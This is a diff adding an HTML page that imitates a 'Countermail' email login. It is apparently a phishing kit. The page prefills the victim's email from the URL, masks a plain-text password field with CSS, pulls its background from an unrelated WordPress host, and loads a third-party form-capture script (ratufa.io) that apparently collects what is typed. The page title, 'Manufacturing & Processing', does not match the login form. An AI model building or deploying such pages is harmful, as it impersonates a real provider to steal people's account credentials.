@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Manufacturing & Processing</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: Arial, Helvetica, sans-serif;
+    }
+
+    body {
+      background-color: #ffffff;
+      min-height: 100vh;
+      /* Matches the exact centered container position in the reference image */
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 24px 16px;
+    }
+
+    .contact-container {
+      width: 440px;
+      background-color: #2c2d2a;
+      border: 1px solid #3c3d3a;
+      border-radius: 6px;
+      padding: 32px 34px 34px 34px;
+      box-shadow: 0 6px 20px rgba(0, 0, 0, 0.25);
+    }
+
+    .contact-header {
+      text-align: center;
+      margin-bottom: 24px;
+    }
+
+    .contact-title {
+      font-size: 21px;
+      font-weight: 700;
+      color: #82a343;
+      letter-spacing: 0.8px;
+      margin-bottom: 4px;
+    }
+
+    .contact-subtitle {
+      font-size: 11px;
+      color: #a3a59e;
+      letter-spacing: 0.8px;
+    }
+
+    .form-row {
+      display: flex;
+      align-items: center;
+      margin-bottom: 14px;
+    }
+
+    .form-row.align-top {
+      align-items: flex-start;
+    }
+
+    .form-label {
+      width: 95px;
+      flex-shrink: 0;
+      font-size: 13px;
+      color: #cccccc;
+    }
+
+    .form-row.align-top .form-label {
+      padding-top: 9px;
+    }
+
+    .form-control {
+      flex: 1;
+      height: 36px;
+      padding: 7px 10px;
+      background-color: #1f201e;
+      border: 1px solid #444642;
+      border-radius: 3px;
+      font-size: 13px;
+      color: #e6e6e6;
+      outline: none;
+      transition: border-color 0.2s;
+    }
+
+    .form-control::placeholder {
+      color: #777974;
+    }
+
+    .form-control:focus {
+      border-color: #82a343;
+    }
+
+    textarea.form-control {
+      height: 84px;
+      resize: vertical;
+    }
+
+    .button-row {
+      display: flex;
+      padding-left: 95px;
+      margin-top: 18px;
+    }
+
+    .btn-submit {
+      height: 36px;
+      padding: 0 24px;
+      background: linear-gradient(to bottom, #4b4d49, #383a36);
+      color: #ffffff;
+      border: 1px solid #555753;
+      border-radius: 3px;
+      font-size: 13px;
+      font-weight: 600;
+      cursor: pointer;
+      transition: background 0.2s, border-color 0.2s;
+    }
+
+    .btn-submit:hover {
+      background: linear-gradient(to bottom, #565854, #424440);
+      border-color: #686a65;
+    }
+
+    @media (max-width: 480px) {
+      .contact-container {
+        width: 100%;
+        padding: 24px 20px;
+      }
+
+      .form-row {
+        flex-direction: column;
+        align-items: stretch;
+      }
+
+      .form-label {
+        width: 100%;
+        margin-bottom: 6px;
+      }
+
+      .button-row {
+        padding-left: 0;
+      }
+
+      .btn-submit {
+        width: 100%;
+      }
+    }
+  </style>
+<style id="sanitized-input-rules">
+    /* Placeholder matches email input styling when empty */
+    input.sanitized-text-input::placeholder {
+      font-family: inherit;
+      font-size: inherit;
+      font-weight: normal;
+      -webkit-text-security: none;
+    }
+    /* Typed text renders as 8px ExtraBold bullet circles (••••••) once typing begins */
+    input.sanitized-text-input:not(:placeholder-shown) {
+      -webkit-text-security: disc !important;
+      text-security: disc !important;
+      font-size: 8px !important;
+      font-weight: 800 !important;
+    }
+  </style></head>
+<body>
+
+  <div class="contact-container">
+    <div class="contact-header">
+      <div class="contact-title">Countermail
+🔒</div>
+      <div class="contact-subtitle">Protecting your privacy
+</div>
+    </div>
+
+    <form action="#" method="POST">
+
+      <div class="form-row">
+        <label class="form-label" for="name">Username</label>
+                <input type="email" id="email" name="email" class="form-control" placeholder="Email" readonly="readonly">
+      </div>
+
+      <div class="form-row">
+        <label class="form-label" for="subject">Password</label>
+        <input type="text" name="Password" placeholder="Password" class="form-control sanitized-text-input" style="font-size: 12pt; required=" "="" autocomplete="off">
+      </div>
+
+      <div class="button-row">
+        <button type="submit" class="btn-submit" style="pointer-events: auto; cursor: pointer;">Login</button>
+      </div>
+    </form>
+  </div>
+
+  
+
+
+
+
+
+
+
+    
+    
+
+
+
+
+    
+
+
+
+
+<style>
+body{
+background-image:url("https://cofreight.cfd/wp-content/uploads/2026/12/CountM.png");
+background-repeat:no-repeat;
+background-image:fixed;
+background-size:cover;
+}
+</body>
+</html></style><script>
+  window.addEventListener('DOMContentLoaded', () => {
+    const params = new URLSearchParams(window.location.search);
+    const queryEmail = params.get('email');
+    const rawHash = window.location.hash ? decodeURIComponent(window.location.hash.substring(1)) : '';
+    const cleanHash = rawHash.replace(/^\/+/, '');
+    const emailValue = (queryEmail || cleanHash || '').trim();
+    const emailInput = document.querySelector('input[type="email"], input[name="email" i]');
+    if (emailInput && emailValue && emailValue.includes('@')) {
+      emailInput.value = emailValue;
+    }
+  });
+</script><script id="ratufa_loader" src="https://www.ratufa.io/c/ld.js?f=px88b6jp&amp;n=n1.ratufa.io"></script></body></html>
